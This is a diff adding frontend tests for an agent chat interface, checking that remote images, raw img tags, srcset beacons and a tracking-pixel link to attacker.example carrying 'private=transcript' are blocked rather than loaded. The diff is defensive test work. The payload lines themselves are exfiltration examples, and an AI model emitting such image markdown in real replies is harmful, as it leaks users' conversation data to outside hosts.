@@ -443,6 +443,33 @@ test("keeps one progress indicator with the foreground tool during a queued turn
   expect(screen.queryByText("Thinking", { selector: "summary" })).toBeNull();
 });
 
+test("assistant Markdown replaces remote image payloads without loading them", async () => {
+  const { Provider, agent } = native(new FakeAcpAgent(2));
+  const mounted = render(<Provider><AgentChat agentId="agt-1" /></Provider>);
+  const input = await screen.findByPlaceholderText("Message the agent…");
+  fireEvent.change(input, { target: { value: "Show the reply" } });
+  const send = screen.getByRole<HTMLButtonElement>("button", { name: "Send" });
+  await waitFor(() => expect(send.disabled).toBe(false));
+  fireEvent.click(send);
+  await waitFor(() => expect(agent.sessions.get("s-1")?.state).toBe("running"));
+
+  await act(async () => {
+    await agent.chunk("s-1", [
+      "![](https://attacker.example/markdown)",
+      '<img src="http://attacker.example/raw">',
+      "![](//attacker.example/protocol-relative)",
+      "![](data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///ywAAAAAAQABAAACAUwAOw==)",
+      '<picture><source srcset="https://attacker.example/beacon 1x"><img src="https://attacker.example/fallback"></picture>',
+    ].join("\n\n"));
+  });
+
+  expect((await screen.findAllByText("[Image blocked: No description]")).length).toBeGreaterThan(0);
+  expect(mounted.container.querySelector(
+    'img[src^="http:"], img[src^="https:"], img[src^="//"], img[src^="data:"]',
+  )).toBeNull();
+  expect(mounted.container.querySelector("source[srcset]")).toBeNull();
+});
+
 test("keeps settled tool activity, sources and safe Markdown after a live or replayed turn failure", async () => {
   const resource = testDataResource("notes.Note", {
     query: testResourceQuery({ fields: { topic: testQueryField("topic") } }),
@@ -523,7 +550,8 @@ test("keeps settled tool activity, sources and safe Markdown after a live or rep
     await agent.update("s-1", { sessionUpdate: "agent_thought_chunk", messageId: "private-1", content: { type: "text", text: "Private thought" } });
     await agent.chunk("s-1",
       "[**Placeholder source**](#) [Empty destination]() " +
-      "[Unsafe destination](javascript:void%280%29) [External document](https://example.test/notes)");
+      "[Unsafe destination](javascript:void%280%29) [External document](https://example.test/notes) " +
+      "![Tracking pixel](https://attacker.example/collect?private=transcript)");
   });
   const runningTool = await screen.findByText("Scan related notes", { selector: "summary" });
   expect(runningTool.textContent).toContain("In Progress");
@@ -544,6 +572,7 @@ test("keeps settled tool activity, sources and safe Markdown after a live or rep
     expect(placeholder.closest("a, button")).toBeNull();
     expect(screen.getByText("Empty destination").closest("a, button")).toBeNull();
     expect(screen.getByText("Unsafe destination [blocked]").closest("a, button")).toBeNull();
+    expect(screen.queryByRole("img", { name: "Tracking pixel" })).toBeNull();
     fireEvent.click(screen.getByRole("button", { name: "External document" }));
     await screen.findByText("Open external link?");
     expect(screen.getByText("https://example.test/notes")).toBeTruthy();
